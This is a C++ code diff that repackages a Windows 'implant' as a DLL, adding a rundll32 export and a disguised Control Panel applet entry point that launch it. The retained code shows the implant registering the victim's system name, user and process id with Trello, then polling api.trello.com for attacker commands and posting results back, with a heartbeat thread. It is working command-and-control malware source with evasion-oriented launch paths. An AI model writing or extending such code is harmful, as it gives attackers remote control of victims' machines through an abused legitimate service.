@@ -14,6 +14,18 @@
 #include <cstdint>
 #include <windows.h>
 #include <atomic>
+#include <cpl.h>
+
+#ifndef CPL_DEFICON
+#define CPL_DEFICON 0
+#define CPL_DEFNAME (-1)
+#define CPL_DEFINFO (-2)
+#endif
+
+#ifndef CPL_STARTWPARMSA
+#define CPL_STARTWPARMSA 9
+#define CPL_STARTWPARMSW 10
+#endif
 
 std::atomic<int> g_commandPollIntervalSecs{10};
 
@@ -384,10 +396,7 @@ void HeartbeatLoop(const std::string& statusCardId) {
     }
 }
 
-// ------------------------------------------------------------
-// Entry point
-// ------------------------------------------------------------
-int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine, int nCmdShow) {
+static void RunImplant() {
     std::string sysName  = GetSystemName();
     std::string userName = GetLocalUserName();
     std::string pid      = GetPID();
@@ -395,7 +404,7 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine
     std::string myCardId = PostSystemConfig(sysName, userName, pid);
     if (myCardId.empty()) {
         Sleep(5000);
-        return 1;
+        return;
     }
     std::cout << "[+] Registration card posted: " << myCardId << std::endl;
 
@@ -439,7 +448,7 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine
     std::string resp = PostResults(targetKey, "Target has started polling on the Command list", STATUS_LIST_ID);
     if (resp.empty()) {
         std::cerr << "[-] Error: Failed to post status message.\n";
-        return 1;
+        return;
     }
     std::cout << "[+] Status message posted: " << resp << std::endl;
 
@@ -461,5 +470,163 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine
     while (true) {
         std::this_thread::sleep_for(std::chrono::hours(24));
     }
+}
+
+// rundll32-compatible export (signature must match what rundll32 passes)
+extern "C" __declspec(dllexport) void CALLBACK Start(
+    HWND hwnd, HINSTANCE hinst, LPSTR lpszCmdLine, int nCmdShow) {
+    (void)hwnd;
+    (void)hinst;
+    (void)lpszCmdLine;
+    (void)nCmdShow;
+    // Must block here — if Start returns, rundll32 exits and unloads this DLL,
+    // which kills any detached worker threads before they finish.
+    RunImplant();
+}
+
+static bool IsRundll32Invocation(UINT uMsg) {
+    // Control Panel sends small CPL_* ids (1-10, 200); rundll32 passes HINSTANCE as arg 2.
+    return uMsg >= 0x10000;
+}
+
+static void FillNewCplInfo(LPNEWCPLINFOW info) {
+    if (!info) return;
+    info->dwSize = sizeof(NEWCPLINFOW);
+    info->dwFlags = 0;
+    info->dwHelpContext = 0;
+    info->lData = 0;
+    info->hIcon = LoadIcon(nullptr, IDI_APPLICATION);
+    wcscpy(info->szName, L"Target");
+    wcscpy(info->szInfo, L"Target applet");
+    info->szHelpFile[0] = L'\0';
+}
+
+extern "C" __declspec(dllexport) LRESULT CALLBACK CPlApplet(
+    HWND hwndCPl, 
+    UINT uMsg, 
+    LPARAM lParam1, 
+    LPARAM lParam2
+) {
+    if (IsRundll32Invocation(uMsg)) {
+        (void)hwndCPl;
+        (void)lParam1;
+        (void)lParam2;
+        RunImplant();
+        return 0;
+    }
+
+    switch (uMsg) {
+        case CPL_INIT:
+            return TRUE; // Returns TRUE to signal successful initialization
+
+        case CPL_GETCOUNT:
+            return 1; // Number of applets supported by this DLL
+
+        case CPL_INQUIRE: {
+            LPCPLINFO lpCPlInfo = (LPCPLINFO)lParam2;
+            lpCPlInfo->idIcon = CPL_DEFICON;
+            lpCPlInfo->idName = CPL_DEFNAME;
+            lpCPlInfo->idInfo = CPL_DEFINFO;
+            lpCPlInfo->lData = 0;
+            break;
+        }
+
+        case CPL_NEWINQUIRE: {
+            FillNewCplInfo(reinterpret_cast<LPNEWCPLINFOW>(lParam2));
+            break;
+        }
+
+        case CPL_DBLCLK:
+        case CPL_STARTWPARMSA:
+        case CPL_STARTWPARMSW: {
+            RunImplant();
+            break;
+        }
+
+        case CPL_STOP:
+        case CPL_EXIT:
+            break;
+    }
     return 0;
 }
+
+// ------------------------------------------------------------
+// Entry point
+// ------------------------------------------------------------
+
+// int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine, int nCmdShow) {
+//     std::string sysName  = GetSystemName();
+//     std::string userName = GetLocalUserName();
+//     std::string pid      = GetPID();
+
+//     std::string myCardId = PostSystemConfig(sysName, userName, pid);
+//     if (myCardId.empty()) {
+//         Sleep(5000);
+//         return 1;
+//     }
+//     std::cout << "[+] Registration card posted: " << myCardId << std::endl;
+
+//     std::string cmdListId, resListId;
+//     bool gotLists = false;
+
+//     while (!gotLists) {
+//         std::string cardPath = "/1/cards/" + myCardId + "?key=" + API_KEY + "&token=" + TOKEN;
+//         std::wstring wCardPath(cardPath.begin(), cardPath.end());
+//         std::string cardJson = HttpGet(L"api.trello.com", wCardPath.c_str());
+
+//         if (!cardJson.empty()) {
+//             std::string desc = JsonExtractString(cardJson, "desc");
+//             std::cout << "Description: " << desc << std::endl;
+//             size_t p1 = desc.find("\"cmdListId\":\"");
+//             size_t p2 = desc.find("\"resListId\":\"");
+//             if (p1 != std::string::npos && p2 != std::string::npos) {
+//                 p1 += 13;
+//                 size_t e1 = desc.find("\"", p1);
+//                 cmdListId = desc.substr(p1, e1 - p1);
+
+//                 p2 += 13;
+//                 size_t e2 = desc.find("\"", p2);
+//                 resListId = desc.substr(p2, e2 - p2);
+
+//                 gotLists = true;
+//                 std::cout << "[+] Received private lists: CMD=" << cmdListId
+//                           << " RES=" << resListId << std::endl;
+//             }
+//         }
+
+//         if (!gotLists) {
+//             std::cout << "[*] Waiting for attacker to provision lists...\n";
+//             Sleep(5000);
+//         }
+//     }
+
+//     std::string targetKey = sysName + "|" + userName + "|" + pid;
+
+//     std::string statusCardId;
+//     std::string resp = PostResults(targetKey, "Target has started polling on the Command list", STATUS_LIST_ID);
+//     if (resp.empty()) {
+//         std::cerr << "[-] Error: Failed to post status message.\n";
+//         return 1;
+//     }
+//     std::cout << "[+] Status message posted: " << resp << std::endl;
+
+//     size_t pos = resp.find("\"id\":\"");
+//     if (pos != std::string::npos) {
+//         pos += 6;
+//         size_t end = resp.find("\"", pos);
+//         if (end != std::string::npos) {
+//             statusCardId = resp.substr(pos, end - pos);
+//         }
+//     }
+
+//     std::thread cmdThread(CommandPollingLoop, cmdListId, resListId);
+//     std::thread heartbeatThread(HeartbeatLoop, statusCardId);
+//     cmdThread.detach();
+//     heartbeatThread.detach();
+
+//     std::cout << "[+] Both threads running. Main thread will now wait indefinitely...\n";
+//     while (true) {
+//         std::this_thread::sleep_for(std::chrono::hours(24));
+//     }
+//     return 0;
+// }
